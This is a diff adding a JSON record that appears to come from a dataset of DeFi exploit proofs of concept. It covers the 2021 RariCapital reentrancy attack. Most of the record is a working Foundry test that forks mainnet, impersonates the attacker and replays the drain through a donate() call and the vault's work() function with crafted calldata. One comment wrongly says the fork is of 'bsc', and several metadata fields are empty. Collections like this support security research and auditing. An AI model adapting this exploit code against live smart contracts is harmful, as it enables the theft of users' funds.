@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20210509_raricapital",
+  "slug": "raricapital_swc107reentranc",
+  "vuln_type": "SWC-107-Reentrancy",
+  "protocol_name": "RariCapital",
+  "attack_date": "2021-05-09",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "RariCapital - Cross Contract Reentrancy",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity 0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n/*\n    Attack tx: https://etherscan.com/tx/0x171072422efb5cd461546bfe986017d9b5aa427ff1c07ebe8acc064b13a7b7be\n    Tenderly.co: https://dashboard.tenderly.co/tx/mainnet/0x171072422efb5cd461546bfe986017d9b5aa427ff1c07ebe8acc064b13a7b7be/\n    Debug transaction: https://phalcon.blocksec.com/tx/eth/0x171072422efb5cd461546bfe986017d9b5aa427ff1c07ebe8acc064b13a7b7be\n    \n    run: forge test --contracts ./src/test/RariCapital_exp.sol -vvv  */\ninterface Bank {\n    function work(uint256 id, address goblin, uint256 loan, uint256 maxReturn, bytes calldata data) external payable;\n}\n\ncontract ContractTest is Test {\n    Bank vault = Bank(0x67B66C99D3Eb37Fa76Aa3Ed1ff33E8e39F0b9c7A);\n    IERC20 fakeToken = IERC20(payable(0x2f755e8980f0c2E81681D82CCCd1a4BD5b4D5D46));\n    address attacker = address(0xCB36b1ee0Af68Dce5578a487fF2Da81282512233);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"mainnet\", 12_394_009); //fork bsc at block 12394009\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"[Start] ETH Balance of attacker\", attacker.balance, 18);\n\n        bytes memory data =\n            hex\"00000000000000000000000081796c4602b82054a727527cd16119807b8c7608000000000000000000000000000000000000000000000000000000000000004000000000000000000000000000000000000000000000000000000000000000600000000000000000000000002f755e8980f0c2e81681d82cccd1a4bd5b4d5d4600000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000\";\n\n        cheats.startPrank(0xCB36b1ee0Af68Dce5578a487fF2Da81282512233, 0xCB36b1ee0Af68Dce5578a487fF2Da81282512233);\n        (bool success, bytes memory result) = address(0x2f755e8980f0c2E81681D82CCCd1a4BD5b4D5D46).call{\n            value: 1_031_000_000_000_000_000_000\n        }(abi.encodeWithSignature(\"donate()\"));\n\n        vault.work{value: 100_000_000}(\n            0, 0x9EED7274Ea4b614ACC217e46727d377f7e6F9b24, 0, 100_000_000_000_000_000_000_000, data\n        );\n\n        emit log_named_decimal_uint(\"[End] ETH Balance of attacker\", attacker.balance, 18);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2021-05/RariCapital_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false
+  }
+}
